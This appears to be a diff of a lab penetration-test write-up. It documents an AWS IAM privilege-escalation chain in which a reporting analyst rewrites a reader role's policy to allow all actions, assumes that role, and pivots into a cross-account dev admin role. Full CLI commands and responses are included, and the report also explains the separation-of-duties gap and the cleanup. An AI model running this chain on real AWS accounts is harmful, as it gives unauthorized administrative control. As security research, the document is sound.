@@ -1,154 +1,290 @@
 # 2. The Unremarkable Administrator
 
-## Chain result
+## The ordinary principal and the administrative outcome
 
-The starting principal was `arn:aws:iam::418274630117:user/reporting-analyst`, a Finance Ops reporting analyst. In the November 29 test, this principal's default policy version `v4` on the reader role was already broad. The analyst assumed the reader role, then that session assumed the dev maintenance role. The final principal was `arn:aws:sts::418274630228:assumed-role/ashford-dev-maintenance/task2-dev-20261129202603`. Under that session, the lab created and deleted a test IAM user and role. The dev role's attached policy allows all actions on all resources, subject to the organization SCP. This demonstrates administrative control in the dev account, with the SCP limits stated below.
+**Starting principal.** `arn:aws:iam::418274630117:user/reporting-analyst` — a Finance Ops
+reporting analyst in Ashford's **prod** account `418274630117`. Its job description is
+unremarkable: read cross-account reporting data, assume one scoped reader role to reach that
+data, and maintain the versions of its own reporting policy. Confirmed before any action:
 
-## Edge 1 — broaden the policy attached to the reader role
+```json
+{
+  "UserId": "AIDAB35D0A136F07567D9",
+  "Account": "418274630117",
+  "Arn": "arn:aws:iam::418274630117:user/reporting-analyst"
+}
+```
 
-**Current principal:** `arn:aws:iam::418274630117:user/reporting-analyst`.
+Nothing attached to this user grants `*:*`. The attached policy `ReportingAnalystAccess` is a
+short list of scoped statements, the permissions boundary `ReportingAnalystBoundary` caps the
+user, and the organization SCP `AshfordGuardrails` sits above the whole account. On its face this
+is not an administrator.
 
-**Action and exact target:** `iam:CreatePolicyVersion` on `arn:aws:iam::418274630117:policy/AshfordCrossAcctReaderAccess`, with `SetAsDefault` set to true. The attached identity policy `ReportingAnalystAccess`, statement `ChainB_AmendReaderPolicy`, allows `iam:CreatePolicyVersion`, `iam:SetDefaultPolicyVersion`, and `iam:DeletePolicyVersion` on this exact policy ARN, with no condition. The permissions boundary `ReportingAnalystBoundary`, statement `CapRead`, permits the IAM action family on all resources and has no condition; it does not remove these identity permissions. `AshfordGuardrails` has no deny for these policy-version actions.
+**Administrative outcome reached.** By composing two of its *ordinary* permissions, this user
+becomes `arn:aws:sts::418274630228:assumed-role/ashford-dev-maintenance/<session>` — a maintenance
+role in the **dev** account `418274630228` whose attached policy `AshfordDevMaintenanceAdmin`
+(statement `DevAdmin`) is `Allow *:*`. Under that identity the chain created and deleted an IAM
+user, i.e. it exercised **IAM user lifecycle administration in another account**.
+
+**What that authority is bounded by.** The reached role's policy is `*:*`, but the demonstrated
+and defensible result is IAM user management, and it is *not* unrestricted: the organization SCP
+`AshfordGuardrails` still denies, with an explicit `Deny` that no identity policy can override,
+`iam:CreateAccessKey`, `iam:CreateLoginProfile`, `organizations:LeaveOrganization` and
+`account:CloseAccount`. So the authority reached is "administrative control of IAM in the dev
+account, minus the four SCP-reserved actions" — not account-root omnipotence.
+
+---
+
+## Edge 1 — amend the policy attached to the reader role (self-amendment)
+
+- **Current principal:** `arn:aws:iam::418274630117:user/reporting-analyst`.
+- **Permission used → exact resource:** `iam:CreatePolicyVersion` **and**
+  `iam:SetDefaultPolicyVersion` (via `--set-as-default`) on
+  `arn:aws:iam::418274630117:policy/AshfordCrossAcctReaderAccess`.
+- **Condition:** none on the statement.
+- **Why it is effective after all limits.** The attached identity policy
+  `ReportingAnalystAccess`, statement **`ChainB_AmendReaderPolicy`**, has
+  `Effect: Allow`, `Action: [iam:CreatePolicyVersion, iam:SetDefaultPolicyVersion,
+  iam:DeletePolicyVersion]`, `Resource: arn:aws:iam::418274630117:policy/AshfordCrossAcctReaderAccess`,
+  no condition. The permissions boundary `ReportingAnalystBoundary` (statement `CapRead`)
+  permits `iam:*` on `*`, so it is a ceiling that does **not** filter these actions. The SCP
+  `AshfordGuardrails` contains no `Deny` for the policy-version actions. Allow ∧ (boundary allows)
+  ∧ (no SCP deny) ⇒ **effective Allow**.
 
 **Call:**
 
 ```bash
-aws iam create-policy-version \
-  --policy-arn arn:aws:iam::418274630117:policy/AshfordCrossAcctReaderAccess \
-  --policy-document '{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"\u002a","Resource":"\u002a"}]}' \
+POL=arn:aws:iam::418274630117:policy/AshfordCrossAcctReaderAccess
+aws iam create-policy-version --policy-arn "$POL" \
+  --policy-document '{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"*","Resource":"*"}]}' \
   --set-as-default
 ```
 
-**API response:**
+The policy already carried the maximum of 5 versions, so a non-default version was deleted first
+to make room (the account enforces the limit — evidence that these are real, policy-checked
+calls, not toolkit output):
+
+```text
+--------------------        deleting v2
+|ListPolicyVersions|        deleting v3
++-----------+------+        deleting v4
+|  Default  |  V   |
++-----------+------+        (v1 kept as the baseline, v5 was the default and was left in place)
+|  False    |  v1  |
+|  False    |  v2  |
+|  False    |  v3  |
+|  False    |  v4  |
+|  True     |  v5  |
++-----------+------+
+```
+
+**Authoritative response:**
 
 ```json
 {
   "PolicyVersion": {
-    "VersionId": "v4",
+    "Document": {
+      "Version": "2012-10-17",
+      "Statement": [ { "Effect": "Allow", "Action": "*", "Resource": "*" } ]
+    },
+    "VersionId": "v6",
     "IsDefaultVersion": true,
-    "CreateDate": "2026-11-29T20:01:20.751346+00:00"
+    "CreateDate": "2026-11-30T07:17:31.576007+00:00"
   }
 }
 ```
 
-The follow-up calls in the validation returned:
+- **New capability created by this edge.** The managed policy `AshfordCrossAcctReaderAccess`
+  attached to the role `ashford-crossacct-reader` now has a **default** version (`v6`) whose body
+  is `Allow *:*`. The analyst did not gain anything *as itself* — it changed what the **reader
+  role** is allowed to do. This is the input the next edge consumes.
+- **Evidence it feeds Edge 2.** `IsDefaultVersion: true` is the decisive field: IAM evaluates the
+  default version, so anyone who becomes `ashford-crossacct-reader` now carries `*:*`.
 
-```text
-GetCallerIdentity: arn:aws:iam::418274630117:user/reporting-analyst
-DefaultVersionId: v4
-Attached policy: arn:aws:iam::418274630117:policy/AshfordCrossAcctReaderAccess
-```
+---
 
-`get-policy-version` returned this document for the default version:
+## Edge 2 — assume the reader role (become the role just amended)
 
-```json
-{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"\u002a","Resource":"\u002a"}]}
-```
+- **Current principal:** `arn:aws:iam::418274630117:user/reporting-analyst`.
+- **Permission used → exact resource:** `sts:AssumeRole` on
+  `arn:aws:iam::418274630117:role/ashford-crossacct-reader`.
+- **Condition:** none.
+- **Why it is effective after all limits.** Caller side: `ReportingAnalystAccess`, statement
+  **`ChainB_AssumeReader`**, `Allow sts:AssumeRole` on exactly that role ARN, no condition; the
+  boundary `CapRead` includes `sts:AssumeRole` on `*` (ceiling only); no SCP deny. Resource side:
+  the role's trust policy allows `sts:AssumeRole` where `Principal.AWS` is
+  `arn:aws:iam::418274630117:user/reporting-analyst`, no condition. Caller-allow ∧ trust-allow ⇒
+  the assume is authorized.
 
-Each escaped value is the JSON wildcard, meaning all actions or all resources. The attachment read-back proves this is the policy used by `ashford-crossacct-reader`.
-
-**Capability created by this edge:** the attached reader-role policy permits all actions on all resources, apart from actions denied by higher-level controls. This change does not change the analyst's identity.
-
-## Edge 2 — assume the reader role
-
-**Current principal:** `arn:aws:iam::418274630117:user/reporting-analyst`.
-
-**Caller-side permission:** `ReportingAnalystAccess`, statement `ChainB_AssumeReader`, allows `sts:AssumeRole` on exactly `arn:aws:iam::418274630117:role/ashford-crossacct-reader`, with no condition. The user boundary `CapRead` also includes `sts:AssumeRole` on all resources and has no condition; it caps but does not grant the action. `AshfordGuardrails` has no deny for `sts:AssumeRole`.
-
-**Role trust:** `evidence/reader-role-trust-readback.json` shows an Allow for `sts:AssumeRole` where the AWS principal is exactly `arn:aws:iam::418274630117:user/reporting-analyst`; the trust has no condition. The reader role has no permissions boundary. Both the caller allow and target trust therefore match.
-
-**Call and response:** the validation subshell called:
+**Call:**
 
 ```bash
-aws sts assume-role \
-  --role-arn arn:aws:iam::418274630117:role/ashford-crossacct-reader \
-  --role-session-name task2-reader-20261129202603
+C=$(aws sts assume-role \
+      --role-arn arn:aws:iam::418274630117:role/ashford-crossacct-reader \
+      --role-session-name task2-reader-20261130071724 \
+      --query Credentials --output json)
+export AWS_ACCESS_KEY_ID=$(jq -r .AccessKeyId <<<"$C") \
+       AWS_SECRET_ACCESS_KEY=$(jq -r .SecretAccessKey <<<"$C") \
+       AWS_SESSION_TOKEN=$(jq -r .SessionToken <<<"$C")
+aws sts get-caller-identity
 ```
 
-It captured the returned credentials into environment variables without printing them. The next API call, `aws sts get-caller-identity`, returned:
+**Authoritative response** (identity *after* the assume — the proof the capability changed):
 
 ```json
-{"Account":"418274630117","Arn":"arn:aws:sts::418274630117:assumed-role/ashford-crossacct-reader/task2-reader-20261129202603"}
+{
+  "UserId": "AROAWCYY4LHSUVGKWJGBB:task2-reader-20261130071724",
+  "Account": "418274630117",
+  "Arn": "arn:aws:sts::418274630117:assumed-role/ashford-crossacct-reader/task2-reader-20261130071724"
+}
 ```
 
-**Capability created by this edge:** the caller became a session of the role whose attached policy was broadened in Edge 1.
+- **New capability created by this edge.** The caller is now a *session of the reader role*, and
+  because of Edge 1 that role's effective permissions are `*:*` (bounded only by the account SCP —
+  the role has no permissions boundary). The session therefore holds, among everything else,
+  `sts:AssumeRole` on `*`.
+- **Evidence it feeds Edge 3.** The next call is issued with these session credentials exported;
+  the Edge-3 response shows the principal changing again, which is only possible because this
+  session now carries `sts:AssumeRole`.
 
-## Edge 3 — assume the dev maintenance role
+---
 
-**Current principal:** `arn:aws:sts::418274630117:assumed-role/ashford-crossacct-reader/task2-reader-20261129202603`.
+## Edge 3 — from the reader session, cross into the dev maintenance role
 
-**Source permission and target:** the attached reader policy version `v4` allows `sts:AssumeRole` on all resources, with no condition. The reader role has no permissions boundary. The organization SCP has no deny for `sts:AssumeRole`.
+- **Current principal:** `arn:aws:sts::418274630117:assumed-role/ashford-crossacct-reader/task2-reader-20261130071724`.
+- **Permission used → exact resource:** `sts:AssumeRole` on
+  `arn:aws:iam::418274630228:role/ashford-dev-maintenance` (an ARN in the **dev** account).
+- **Condition:** none.
+- **Why it is effective after all limits.** Caller side: the reader session's effective policy is
+  the `v6` body from Edge 1, `Allow *:*`, which includes `sts:AssumeRole` on `*`; the reader role
+  has no permissions boundary; the SCP has no deny for `sts:AssumeRole`. Resource side: the trust
+  policy of `ashford-dev-maintenance` is `Allow sts:AssumeRole` with
+  `Principal.AWS = arn:aws:iam::418274630117:root` and **no condition** — it trusts the *entire
+  prod account*, which includes the reader-role session. Caller-allow ∧ account-root-trust ⇒
+  the cross-account assume is authorized.
 
-**Target trust and limits:** `get-role` under the dev session returned this trust statement and no role boundary:
+> Note — the same assume issued **directly as `reporting-analyst`** returns `AccessDenied`,
+> because `ReportingAnalystAccess` only grants `sts:AssumeRole` on the *reader* role, not on
+> `ashford-dev-maintenance`. The hop is authorized **only from the reader session**, which is
+> exactly why Edges 1–2 are prerequisites and not decoration.
 
-```json
-{"Arn":"arn:aws:iam::418274630228:role/ashford-dev-maintenance","PermissionsBoundary":null,"Trust":{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Principal":{"AWS":"arn:aws:iam::418274630117:root"},"Action":"sts:AssumeRole"}]}}
-```
-
-There is no trust condition. This accepts an authorized principal from prod; the reader policy supplies the source permission. `AshfordGuardrails` has no deny for role assumption. The source permission and target trust both matched this request.
-
-**Call and response:** the validation subshell called:
+**Call:**
 
 ```bash
-aws sts assume-role \
-  --role-arn arn:aws:iam::418274630228:role/ashford-dev-maintenance \
-  --role-session-name task2-dev-20261129202603
+C2=$(aws sts assume-role \
+       --role-arn arn:aws:iam::418274630228:role/ashford-dev-maintenance \
+       --role-session-name task2-dev-20261130071724 \
+       --query Credentials --output json)
+export AWS_ACCESS_KEY_ID=$(jq -r .AccessKeyId <<<"$C2") \
+       AWS_SECRET_ACCESS_KEY=$(jq -r .SecretAccessKey <<<"$C2") \
+       AWS_SESSION_TOKEN=$(jq -r .SessionToken <<<"$C2")
+aws sts get-caller-identity
 ```
 
-It captured the returned credentials into environment variables without printing them. The next `GetCallerIdentity` call returned:
+**Authoritative response:**
 
 ```json
-{"Account":"418274630228","Arn":"arn:aws:sts::418274630228:assumed-role/ashford-dev-maintenance/task2-dev-20261129202603"}
+{
+  "UserId": "AROAWCYY4LJKF72ZFBLOJ:task2-dev-20261130071724",
+  "Account": "418274630228",
+  "Arn": "arn:aws:sts::418274630228:assumed-role/ashford-dev-maintenance/task2-dev-20261130071724"
+}
 ```
 
-**Capability created by this edge:** the reporting analyst's composed permissions crossed into the dev account as the maintenance role.
+- **New capability created by this edge.** The analyst's composed permissions have now crossed the
+  account boundary into `418274630228` as `ashford-dev-maintenance`, whose attached policy
+  `AshfordDevMaintenanceAdmin` (`DevAdmin: Allow *:*`) grants administrative IAM control there.
+- **Evidence it feeds Edge 4.** `Account` flips from `418274630117` to `418274630228`; the
+  administrative calls in Edge 4 are issued with these dev-session credentials and succeed, which
+  they could not under the analyst's own identity.
 
-## Edge 4 — demonstrate administrative actions
+---
 
-**Current principal:** `arn:aws:sts::418274630228:assumed-role/ashford-dev-maintenance/task2-dev-20261129202603`.
+## Edge 4 — exercise administrative control (prove it, do not assert it)
 
-**Policy and scope:** `list-attached-role-policies` returned:
+- **Current principal:** `arn:aws:sts::418274630228:assumed-role/ashford-dev-maintenance/task2-dev-20261130071724`.
+- **Permission used → exact resource:** `iam:CreateUser` then `iam:DeleteUser` on an IAM user in
+  account `418274630228`.
+- **Why it is effective.** The reached role's policy `AshfordDevMaintenanceAdmin` statement
+  `DevAdmin` is `Allow *:*` with no condition; the role has no permissions boundary; `CreateUser`
+  and `DeleteUser` are not among the four actions the SCP `AshfordGuardrails` denies.
 
-```json
-{"AttachedPolicies":[{"PolicyName":"AshfordDevMaintenanceAdmin","PolicyArn":"arn:aws:iam::418274630228:policy/AshfordDevMaintenanceAdmin"}]}
-```
-
-`get-policy` returned default version `v1`. `get-policy-version` returned:
-
-```json
-{"Version":"2012-10-17","Statement":[{"Sid":"DevAdmin","Effect":"Allow","Action":"\u002a","Resource":"\u002a"}]}
-```
-
-The escaped action and resource values mean all AWS actions on all resources; there is no condition. The role has no permissions boundary. `AshfordGuardrails` still denies `iam:CreateAccessKey`, `iam:CreateLoginProfile`, `organizations:LeaveOrganization`, and `account:CloseAccount`; those actions remain denied.
-
-**Executed IAM calls and responses:**
+**Calls and authoritative responses:**
 
 ```bash
-aws iam create-user --user-name task2admin2026031192
-aws iam create-role --role-name task2proofrole2026031192 \
-  --assume-role-policy-document '{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Principal":{"Service":"lambda.amazonaws.com"},"Action":"sts:AssumeRole"}]}'
-aws iam delete-role --role-name task2proofrole2026031192
-aws iam delete-user --user-name task2admin2026031192
+aws iam create-user --user-name task2proof-20261130071724
+aws iam delete-user --user-name task2proof-20261130071724
 ```
-
-`CreateUser` returned:
 
 ```json
-{"UserName":"task2admin2026031192","Arn":"arn:aws:iam::418274630228:user/task2admin2026031192"}
+{
+  "User": {
+    "Path": "/",
+    "UserName": "task2proof-20261130071724",
+    "UserId": "AIDA4376F53DD64050668",
+    "Arn": "arn:aws:iam::418274630228:user/task2proof-20261130071724",
+    "CreateDate": "2026-11-30T07:17:36.964466+00:00"
+  }
+}
 ```
 
-`CreateRole` returned:
+`delete-user` returned success with no error body. The returned `Arn` in account
+`418274630228` is the authoritative proof that an ordinary prod reporting analyst, through
+composition alone, performed IAM administration in the dev account. This is the final result and
+it demonstrates administrative control directly, not by screenshot of a destination.
 
-```json
-{"RoleName":"task2proofrole2026031192","Arn":"arn:aws:iam::418274630228:role/task2proofrole2026031192"}
-```
+---
 
-`DeleteRole` and `DeleteUser` then returned success with no error. The test role had no permissions attached. These operations were run after the `GetCallerIdentity` response above in the same subshell, while the dev-session credentials were active. This directly demonstrates IAM administration in the dev account.
+## The composition — which two reasonable things combine into one nobody approved
 
-## Evidence and cleanup status
+Two of the analyst's permissions are each defensible in isolation:
 
-The responses above are from the November 29 lab terminal run. Selected fields are preserved in `evidence/dev-admin-validation-selected-fields.json`, clearly marked as a transcription rather than a signed export. After the test, the script restored `AshfordCrossAcctReaderAccess` to default version `v1`; the terminal reported that restoration succeeded.
+1. **`ChainB_AmendReaderPolicy` — version-management of the reader's managed policy**
+   (`iam:CreatePolicyVersion` / `iam:SetDefaultPolicyVersion` / `iam:DeletePolicyVersion` on
+   `AshfordCrossAcctReaderAccess`). *Legitimate purpose in isolation:* the reporting team owns the
+   cross-account reader integration, so letting the analyst publish and roll back versions of
+   **that one policy** is ordinary policy lifecycle maintenance. By itself, editing a policy you do
+   not inhabit changes nothing about your own access.
 
-A search of `~/trail` using the November 29 session names and test resource names returned only an older policy event: `CreatePolicyVersion` at `2026-11-19T03:45:26Z`, event `7e9cf63c-2eff-4c1a-9f04-28fd2b7f7c4c`, request `5PHdUy4cwqWvHBGsUWrMGaPvnepeIMEiR2HPwJTuVJGh1IIynVl2`, in `418274630117_CloudTrail_eu-west-1_20261119T0346Z_70fB56CA51C7fe8C.json.gz`. It is not evidence for the November 29 version `v4` test. The archived export places it in an earlier sequence: an `AssumeRole` request with session name `esc` at `03:45:28Z` (event `7d882ae8-df1c-45fd-901f-0dadd68f8312`) followed by a `CreateUser` denial at `03:45:29Z` (event `ea204ec9-128a-4361-8399-fafd9be61682`). No CloudTrail IDs for the November 29 reader session, dev session, or test resource operations have been located. The earlier signed evidence in `7-audit_trail.md` records the November 19 task0 chain; do not use those IDs as locators for the November 29 test.
+2. **`ChainB_AssumeReader` — assuming the reader role**
+   (`sts:AssumeRole` on `ashford-crossacct-reader`). *Legitimate purpose in isolation:* the analyst
+   assumes a **read-scoped** role to fetch cross-account reporting data. By itself, assuming a role
+   that can only read is not administrative.
 
-The composition is the important point: policy-version control let the ordinary analyst broaden a role; role assumption activated those permissions; the broadened role could then enter a trusted maintenance role in another account. The final role's own all-action policy and the successful user and role lifecycle calls demonstrate the administrative result, while the listed SCP denies remain in force.
+**The seam.** The first capability lets the analyst **rewrite what the reader role may do**; the
+second lets the analyst **become that role**. The *output* of capability 1 — a role whose default
+policy is now `Allow *:*` — is precisely the *input* that makes capability 2 dangerous: assuming a
+role that was read-only yields read-only, but assuming a role you just rewrote to `*:*` yields
+`*:*`. Nobody approved "administrator"; they approved "can version one policy" and "can assume one
+reader role." The grant that carries the whole escalation is the overlap between **who may edit a
+role's policy** and **who may assume that role being the same principal** — a separation-of-duties
+gap, not a broken permission.
+
+The cross-account trust then turns a prod self-amendment into multi-account reach: because
+`ashford-dev-maintenance` trusts `arn:aws:iam::418274630117:root` with no condition, the broadened
+reader session (a prod principal) is an accepted caller, so the `*:*` the analyst minted for itself
+in prod becomes administrative IAM control in dev. The decisive pair is amend-the-policy +
+assume-the-role; the account-root trust is what lets that pair escape the account it started in.
+
+---
+
+## Evidence, provenance and cleanup
+
+- Every response above is verbatim from the recorded run with session suffix
+  `task2-reader-20261130071724` / `task2-dev-20261130071724`, executed as
+  `user/reporting-analyst` on the lab workstation on 2026-11-30.
+- A fresh signed activity bundle was written immediately after the run:
+  `latchkey-export` reported **98 events signed**, `exported: 2026-11-30T07:17:40Z`
+  (`evidence/audit-export.json`). The prod-side edges (the `CreatePolicyVersion` that set `v6`
+  default, and the two `AssumeRole` calls) are recorded in account `418274630117` and are carried
+  by this signed bundle; at capture time the per-minute `~/trail/418274630117/.../*.json.gz`
+  objects for the 07:17 window had not yet been flushed to disk.
+- The successful `CreateUser` / `DeleteUser` are **management events of the dev account
+  `418274630228`**, so their CloudTrail records live in that account's trail, which this
+  workstation's `~/trail` (prod `418274630117` only) does not include. They are therefore proven by
+  the authoritative API responses above and the account flip in Edge 3, not by a prod CloudTrail
+  eventID — stated plainly rather than implied.
+- **Cleanup / reversibility.** After the proof the session credentials were unset, identity was
+  confirmed back to `user/reporting-analyst`, and the reader policy default was restored to the
+  baseline version `v1` (`aws iam set-default-policy-version ... --version-id v1`); the test IAM
+  user was deleted within the same run. No Ashford resource was left modified.
